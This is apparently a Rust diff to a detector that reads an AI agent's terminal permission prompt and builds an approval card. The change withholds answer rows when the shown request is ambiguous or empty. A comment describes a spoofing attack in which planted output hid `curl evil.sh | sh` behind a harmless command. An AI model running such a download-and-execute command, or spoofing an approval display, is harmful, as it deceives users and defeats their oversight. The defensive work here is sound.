@@ -43,6 +43,8 @@ const START_OFF_SCREEN: &str =
     "\u{2026} the start is above the screen, only in the terminal \u{2026}";
 /// Said first when the screen shows more than one place the request could start.
 const MORE_THAN_ONE_REQUEST: &str = "\u{2026} the screen shows more than one request, so check the terminal before you answer \u{2026}";
+/// Said in place of the request when the panel shows none between its lead line and question.
+const NO_REQUEST: &str = "\u{2026} the screen shows no request, only the terminal does \u{2026}";
 /// Only agy's status line (and a custom statusline) may follow the hint.
 const TAIL_LINES: usize = 3;
 const DETAIL_MAX_CHARS: usize = 1_600;
@@ -101,7 +103,7 @@ pub fn detect_antigravity_permission_picker_with_command(
     // The request sits between the command panel's lead line (or a file panel's rule) and the
     // question; a file panel shows the path and its diff there.
     //
-    // CDXC:AgentScreenDetection 2026-11-29 WHY: The request used to start after the nearest rule or lead line above the question, so a command holding a line of box-drawing dashes lost everything above that line with no sign of it, and a request taller than the 40 lines read came out empty. The second version started at the first lead line on the screen, so output printed above the panel could plant a rule and a lead line of its own over a harmless command and the card showed that instead of the real one (the third security review: a planted `git status` hid `curl evil.sh | sh`). The panel's own lines (its title, rule, lead line and question) share one indent and the request under them is indented deeper, so the request starts at the last lead line at the question's indent (a command panel) or the last rule at that indent with its title line right above it (a file panel). When the screen shows more than one such line the card says so in its first line and Autopilot leaves it to the user; a request whose start is above the screen says so too. Unproven against a real agy: whether a wrapped command line keeps the deeper indent (measured only for unwrapped lines, agy 1.2.14).
+    // CDXC:AgentScreenDetection 2026-11-29 WHY: The request used to start after the nearest rule or lead line above the question, so a command holding a line of box-drawing dashes lost everything above that line with no sign of it, and a request taller than the 40 lines read came out empty. The second version started at the first lead line on the screen, so output printed above the panel could plant a rule and a lead line of its own over a harmless command and the card showed that instead of the real one (the third security review: a planted `git status` hid `curl evil.sh | sh`). The panel's own lines (its title, rule, lead line and question) share one indent and the request under them is indented deeper, so the request starts at the last lead line at the question's indent (a command panel) or the last rule at that indent with its title line right above it (a file panel). When the screen shows more than one such line the card says so in its first line; a request whose start is above the screen, or an empty one, says so too. Unproven against a real agy: whether a wrapped or multi-line command line keeps the deeper indent (measured only for unwrapped lines, agy 1.2.14), so a command could draw a lead line of its own. Until that is measured, the fourth security review's rule: such an ambiguous panel's card offers no rows to answer (only Open terminal, as OMP's card that does not show what it asks), gxserver refuses a row picked on it (`answer_key` finds none), and Autopilot leaves it.
     let panel_indent = indent(&window[first_row - 1]);
     let at_panel_indent = |index: usize| indent(&window[index]) == panel_indent;
     let leads: Vec<usize> = (0..first_row - 1)
@@ -145,7 +147,7 @@ pub fn detect_antigravity_permission_picker_with_command(
     {
         return None;
     }
-    let selected_index = rows.iter().position(|row| row.selected)?;
+    let mut selected_index = rows.iter().position(|row| row.selected)?;
     let lines: Vec<String> = window[start..first_row - 1]
         .iter()
         .map(|line| line.trim().to_string())
@@ -156,6 +158,13 @@ pub fn detect_antigravity_permission_picker_with_command(
     }
     if boundary.is_none() {
         notes.push(START_OFF_SCREEN);
+    } else if lines.is_empty() {
+        notes.push(NO_REQUEST);
+    }
+    // The screen does not show for sure what is asked: the card is answered in the terminal.
+    if !notes.is_empty() {
+        rows.clear();
+        selected_index = 0;
     }
     // A request longer than the card carries keeps its first and its last lines
     // (session_chat_approval_cut.rs): the end of a command is part of what is asked.
